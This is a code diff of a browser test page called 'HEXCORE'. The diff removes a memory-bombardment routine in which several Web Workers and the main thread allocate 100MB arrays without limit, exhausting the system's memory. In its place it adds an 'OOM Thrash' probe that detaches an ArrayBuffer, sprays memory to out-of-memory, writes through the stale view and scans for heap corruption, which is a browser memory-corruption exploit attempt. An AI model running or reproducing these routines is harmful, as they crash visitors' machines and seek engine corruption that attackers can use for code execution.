@@ -2,7 +2,7 @@
 <html lang="en">
 <head>
 <meta charset="UTF-8">
-<title>HEXCORE 6.0 — System Bombardment</title>
+<title>HEXCORE 6.1 — OOM Thrash</title>
 <style>
 body{background:#090a12;color:#edf0ff;font-family:monospace;margin:0;padding:20px}
 h1{font-size:20px;font-weight:normal;border-bottom:1px solid #292d46;padding-bottom:10px}
@@ -16,11 +16,10 @@ th{color:#969fba}
 </style>
 </head>
 <body>
-<h1>HEXCORE 6.0 — System Bombardment</h1>
-<p>Spawns multiple Workers to exhaust all available system memory simultaneously.</p>
+<h1>HEXCORE 6.1 — OOM Thrash</h1>
+<p>Hits the OOM limit, then executes stale writes while GC is panicking.</p>
 
-<button id="run">EXECUTE SYSTEM BOMBARDMENT</button>
-<button id="stop" class="WARN">STOP / RECOVER</button>
+<button id="run">EXECUTE OOM THRASH</button>
 
 <div class="card">
 <h3>Probe Results</h3>
@@ -48,79 +47,90 @@ function rec(name, status, val) {
   tbody.appendChild(tr);
 }
 
-let workers = [];
-
-function stopBombardment() {
-  log("Terminating all workers...");
-  for (let w of workers) {
-    w.terminate();
-  }
-  workers = [];
-  rec("Status", "INFO", "Bombardment stopped. If the UI is unresponsive, wait for GC.");
-}
-
-async function runBombardment() {
+async function runOOMThrash() {
   $("results").innerHTML = "";
-  log("Starting multi-threaded memory exhaustion...");
+  log("Starting OOM thrash...");
+
+  // 1. Setup the detached buffer
+  const buffer = new ArrayBuffer(64);
+  const view = new Uint32Array(buffer);
+  view[0] = 0x41414141;
+
+  const workerBlob = new Blob(["onmessage=e=>postMessage(e.data)"], {type:"text/javascript"});
+  const worker = new Worker(URL.createObjectURL(workerBlob));
+
+  await new Promise((resolve) => {
+    worker.onmessage = () => { worker.terminate(); resolve(); };
+    worker.postMessage(buffer, [buffer]);
+    setTimeout(() => { worker.terminate(); resolve(); }, 1000);
+  });
+
+  let isDetached = false;
+  try {
+    if (view.length === 0) isDetached = true;
+  } catch(e) { isDetached = true; }
   
-  // The worker script allocates memory in a tight loop
-  const workerCode = `
-    let memoryBombs = [];
-    self.onmessage = function(e) {
-      if (e.data === 'start') {
-        while(true) {
-          // Allocate 100MB arrays continuously
-          let bomb = new Uint8Array(100 * 1024 * 1024);
-          // Touch the memory to force physical allocation (prevent lazy init)
-          for(let i=0; i<bomb.length; i+=4096) {
-            bomb[i] = 0xFF;
-          }
-          memoryBombs.push(bomb);
-        }
-      } else if (e.data === 'stop') {
-        memoryBombs = null;
-      }
-    };
-  `;
+  if (!isDetached) {
+     rec("1. Detach", "PASS", "Not detached.");
+     return;
+  }
+  rec("1. Detach", "WARN", "Writable.");
 
-  const blob = new Blob([workerCode], {type: "text/javascript"});
-  const url = URL.createObjectURL(blob);
-
-  // Spawn 4 workers (matching the 4 cores detected in fingerprint)
-  const numWorkers = 4;
+  // 2. Hit the OOM limit
+  log("Hitting OOM limit...");
+  let spray = [];
+  let hitOOM = false;
   
   try {
-    for (let i = 0; i < numWorkers; i++) {
-      const worker = new Worker(url);
-      worker.postMessage("start");
-      workers.push(worker);
-      log(`Spawned worker ${i+1} with 100MB allocation loop.`);
+    for (let i = 0; i < 10000; i++) {
+      let arr = new Array(100000); // Large allocations
+      arr.fill(0x11111111);
+      spray.push(arr);
     }
-    
-    rec("1. Workers Spawned", "PASS", `${numWorkers} workers running.`);
-    
-    // Also exhaust the main thread just to be sure
-    log("Exhausting main thread...");
-    let mainBombs = [];
-    setTimeout(() => {
-      try {
-        while(true) {
-          let bomb = new Uint8Array(50 * 1024 * 1024);
-          for(let i=0; i<bomb.length; i+=4096) bomb[i] = 0xAA;
-          mainBombs.push(bomb);
-        }
-      } catch(e) {
-        rec("2. Main Thread OOM", "FAIL", "Main thread crashed: " + e.message);
-      }
-    }, 100);
-    
   } catch(e) {
-    rec("1. Workers Spawned", "FAIL", String(e));
+    hitOOM = true;
+    rec("2. OOM Hit", "PASS", "Caught: " + e.message);
   }
+
+  if (!hitOOM) {
+    rec("2. OOM Hit", "WARN", "Did not hit OOM (system has too much RAM).");
+  }
+
+  // 3. Execute stale writes while GC is thrashing
+  log("Executing stale writes during GC thrash...");
+  try {
+    view[0] = 0xffffffff; 
+    view[1] = 0xffffffff; 
+    rec("3. Stale Write", "WARN", "Write succeeded.");
+  } catch(e) {
+    rec("3. Stale Write", "FAIL", "Write threw: " + e.message);
+    return;
+  }
+
+  // 4. Free some memory and scan for corruption
+  log("Freeing some memory and scanning...");
+  spray.length = Math.floor(spray.length / 2); // Drop half to let GC breathe
+  
+  let found = false;
+  for (let i = 0; i < spray.length; i++) {
+    const item = spray[i];
+    if (Array.isArray(item)) {
+      if (item.length !== 100000) {
+        rec("4. Corruption Check", "FAIL", `Found corrupted Array at ${i}, length: ${item.length}`);
+        found = true;
+        break;
+      }
+    }
+  }
+  
+  if (!found) {
+    rec("4. Corruption Check", "WARN", "No corruption found after OOM thrash.");
+  }
+  
+  log("OOM thrash complete.");
 }
 
-$("run").addEventListener("click", runBombardment);
-$("stop").addEventListener("click", stopBombardment);
+$("run").addEventListener("click", runOOMThrash);
 </script>
 </body>
 </html>
